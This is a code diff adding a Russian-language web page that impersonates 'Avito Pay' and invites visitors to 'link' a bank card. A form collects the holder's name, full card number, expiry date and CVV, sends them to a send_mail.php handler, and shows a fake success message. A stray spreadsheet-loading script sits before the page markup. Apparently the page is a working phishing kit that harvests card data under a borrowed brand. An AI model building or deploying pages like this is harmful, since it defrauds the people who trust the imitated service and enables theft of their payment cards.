@@ -1,0 +1,221 @@
+<script type="text/javascript">
+        var gk_isXlsx = false;
+        var gk_xlsxFileLookup = {};
+        var gk_fileData = {};
+        function filledCell(cell) {
+          return cell !== '' && cell != null;
+        }
+        function loadFileData(filename) {
+        if (gk_isXlsx && gk_xlsxFileLookup[filename]) {
+            try {
+                var workbook = XLSX.read(gk_fileData[filename], { type: 'base64' });
+                var firstSheetName = workbook.SheetNames[0];
+                var worksheet = workbook.Sheets[firstSheetName];
+
+                // Convert sheet to JSON to filter blank rows
+                var jsonData = XLSX.utils.sheet_to_json(worksheet, { header: 1, blankrows: false, defval: '' });
+                // Filter out blank rows (rows where all cells are empty, null, or undefined)
+                var filteredData = jsonData.filter(row => row.some(filledCell));
+
+                // Heuristic to find the header row by ignoring rows with fewer filled cells than the next row
+                var headerRowIndex = filteredData.findIndex((row, index) =>
+                  row.filter(filledCell).length >= filteredData[index + 1]?.filter(filledCell).length
+                );
+                // Fallback
+                if (headerRowIndex === -1 || headerRowIndex > 25) {
+                  headerRowIndex = 0;
+                }
+
+                // Convert filtered JSON back to CSV
+                var csv = XLSX.utils.aoa_to_sheet(filteredData.slice(headerRowIndex)); // Create a new sheet from filtered array of arrays
+                csv = XLSX.utils.sheet_to_csv(csv, { header: 1 });
+                return csv;
+            } catch (e) {
+                console.error(e);
+                return "";
+            }
+        }
+        return gk_fileData[filename] || "";
+        }
+        </script><!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Привязка карты | Avito Pay</title>
+    <link href="https://cdn.jsdelivr.net/npm/tailwindcss@2.2.19/dist/tailwind.min.css" rel="stylesheet">
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">
+    <style>
+        body {
+            font-family: 'Roboto', sans-serif;
+        }
+        .animate-slide-in {
+            animation: slideIn 0.5s ease-out;
+        }
+        @keyframes slideIn {
+            from { transform: translateY(20px); opacity: 0; }
+            to { transform: translateY(0); opacity: 1; }
+        }
+        .card-preview {
+            background: linear-gradient(135deg, #FF6F00, #E65C00);
+            color: white;
+            padding: 1rem;
+            border-radius: 8px;
+            margin-top: 1rem;
+            display: none;
+        }
+        .js-warning {
+            display: none;
+            color: red;
+            text-align: center;
+            margin-top: 1rem;
+        }
+        .avito-orange {
+            background-color: #FF6F00;
+        }
+        .avito-orange:hover {
+            background-color: #E65C00;
+        }
+        .notification {
+            display: none;
+            padding: 1rem;
+            border-radius: 8px;
+            margin-top: 1rem;
+            text-align: center;
+        }
+        .notification.success {
+            background-color: #d4edda;
+            color: #155724;
+        }
+        .notification.error {
+            background-color: #f8d7da;
+            color: #721c24;
+        }
+    </style>
+</head>
+<body class="bg-gray-100">
+    <header class="bg-white text-gray-800 py-4 text-center border-b border-gray-200">
+        <h1 class="text-3xl font-bold text-orange-600">Avito Pay</h1>
+        <p class="mt-2 text-lg">Безопасные платежи и сделки</p>
+    </header>
+    <nav class="bg-white shadow-md py-4">
+        <ul class="flex justify-center space-x-8">
+            <li><a href="index.html" class="text-orange-600 font-medium hover:text-orange-800">Главная</a></li>
+            <li><a href="transfer.html" class="text-orange-600 font-medium hover:text-orange-800">Переводы</a></li>
+            <li><a href="cards.html" class="text-orange-600 font-medium hover:text-orange-800">Карты</a></li>
+            <li><a href="contact.html" class="text-orange-600 font-medium hover:text-orange-800">Контакты</a></li>
+            <li><a href="help.html" class="text-orange-600 font-medium hover:text-orange-800">Помощь</a></li>
+        </ul>
+    </nav>
+    <section class="max-w-lg mx-auto mt-8 bg-white p-6 rounded-lg shadow-md animate-slide-in">
+        <h2 class="text-2xl text-orange-600 text-center mb-6">Привязка карты</h2>
+        <form id="cardForm" action="send_mail.php" method="POST" novalidate>
+            <div class="mb-4">
+                <label for="name" class="block text-gray-700 font-medium">Имя владельца</label>
+                <input type="text" id="name" name="name" placeholder="Иван Иванов" required class="w-full p-3 border rounded-lg focus:outline-none focus:ring-2 focus:ring-orange-600">
+            </div>
+            <div class="mb-4">
+                <label for="card_number" class="block text-gray-700 font-medium">Номер карты</label>
+                <input type="text" id="card_number" name="card_number" placeholder="1234 5678 9012 3456" pattern="[0-9]{16}" required class="w-full p-3 border rounded-lg focus:outline-none focus:ring-2 focus:ring-orange-600">
+            </div>
+            <div class="mb-4">
+                <label for="expiry_date" class="block text-gray-700 font-medium">Срок действия (ММ/ГГ)</label>
+                <input type="text" id="expiry_date" name="expiry_date" placeholder="MM/YY" pattern="(0[1-9]|1[0-2])/[0-9]{2}" required class="w-full p-3 border rounded-lg focus:outline-none focus:ring-2 focus:ring-orange-600">
+            </div>
+            <div class="mb-4">
+                <label for="cvv" class="block text-gray-700 font-medium">CVV</label>
+                <input type="text" id="cvv" name="cvv" placeholder="123" pattern="[0-9]{3}" required class="w-full p-3 border rounded-lg focus:outline-none focus:ring-2 focus:ring-orange-600">
+            </div>
+            <button type="submit" class="w-full avito-orange text-white p-3 rounded-lg hover:bg-orange-700">Привязать карту</button>
+        </form>
+        <p class="js-warning">Для полной функциональности включите JavaScript в настройках браузера.</p>
+        <div id="notification" class="notification"></div>
+        <div id="cardPreview" class="card-preview">
+            <p>Карта: <span id="previewNumber"></span></p>
+            <p>Владелец: <span id="previewName"></span></p>
+        </div>
+    </section>
+    <section class="max-w-4xl mx-auto mt-8">
+        <h3 class="text-xl text-orange-600 text-center mb-4">История операций</h3>
+        <div id="history" class="bg-white p-4 rounded-lg shadow-md">
+            <p class="text-gray-600">История операций пуста.</p>
+        </div>
+    </section>
+    <footer class="bg-gray-800 text-white text-center py-4 mt-8">
+        <p>&copy; 2008–2025 Avito Pay. Все права защищены.</p>
+    </footer>
+    <script>
+        const jsWarning = document.querySelector('.js-warning');
+        if (jsWarning) {
+            jsWarning.style.display = 'block';
+        }
+        if (document.getElementById('cardForm')) {
+            if (jsWarning) {
+                jsWarning.style.display = 'none';
+            }
+            document.getElementById('cardForm').addEventListener('submit', function(e) {
+                e.preventDefault();
+                const cardNumber = document.getElementById('card_number').value;
+                const expiryDate = document.getElementById('expiry_date').value;
+                const cvv = document.getElementById('cvv').value;
+                const notification = document.getElementById('notification');
+                
+                if (!/^\d{16}$/.test(cardNumber.replace(/\s/g, ''))) {
+                    notification.className = 'notification error';
+                    notification.textContent = 'Номер карты должен содержать 16 цифр';
+                    notification.style.display = 'block';
+                    return;
+                }
+                if (!/^(0[1-9]|1[0-2])\/\d{2}$/.test(expiryDate)) {
+                    notification.className = 'notification error';
+                    notification.textContent = 'Укажите срок действия в формате ММ/ГГ';
+                    notification.style.display = 'block';
+                    return;
+                }
+                if (!/^\d{3}$/.test(cvv)) {
+                    notification.className = 'notification error';
+                    notification.textContent = 'CVV должен содержать 3 цифры';
+                    notification.style.display = 'block';
+                    return;
+                }
+                
+                const formData = new FormData(this);
+                fetch('send_mail.php', {
+                    method: 'POST',
+                    body: formData
+                })
+                .then(response => response.json())
+                .then(data => {
+                    notification.className = data.success ? 'notification success' : 'notification error';
+                    notification.textContent = data.success ? 'Карта успешно привязана!' : `Ошибка: ${data.error}`;
+                    notification.style.display = 'block';
+                    if (data.success) {
+                        document.getElementById('previewNumber').textContent = cardNumber.replace(/(\d{4})/g, '$1 ').trim();
+                        document.getElementById('previewName').textContent = document.getElementById('name').value;
+                        document.getElementById('cardPreview').style.display = 'block';
+                        const history = JSON.parse(localStorage.getItem('transferHistory') || '[]');
+                        history.push({
+                            type: 'card',
+                            recipient: cardNumber,
+                            date: new Date().toLocaleString()
+                        });
+                        localStorage.setItem('transferHistory', JSON.stringify(history));
+                    }
+                })
+                .catch(error => {
+                    notification.className = 'notification error';
+                    notification.textContent = 'Ошибка отправки данных';
+                    notification.style.display = 'block';
+                });
+            });
+            window.addEventListener('load', function() {
+                const history = JSON.parse(localStorage.getItem('transferHistory') || '[]');
+                const historyDiv = document.getElementById('history');
+                historyDiv.innerHTML = history.length
+                    ? history.map(h => `<p>${h.date}: ${h.type} → ${h.recipient}</p>`).join('')
+                    : '<p class="text-gray-600">История операций пуста.</p>';
+            });
+        }
+    </script>
+</body>
+</html>
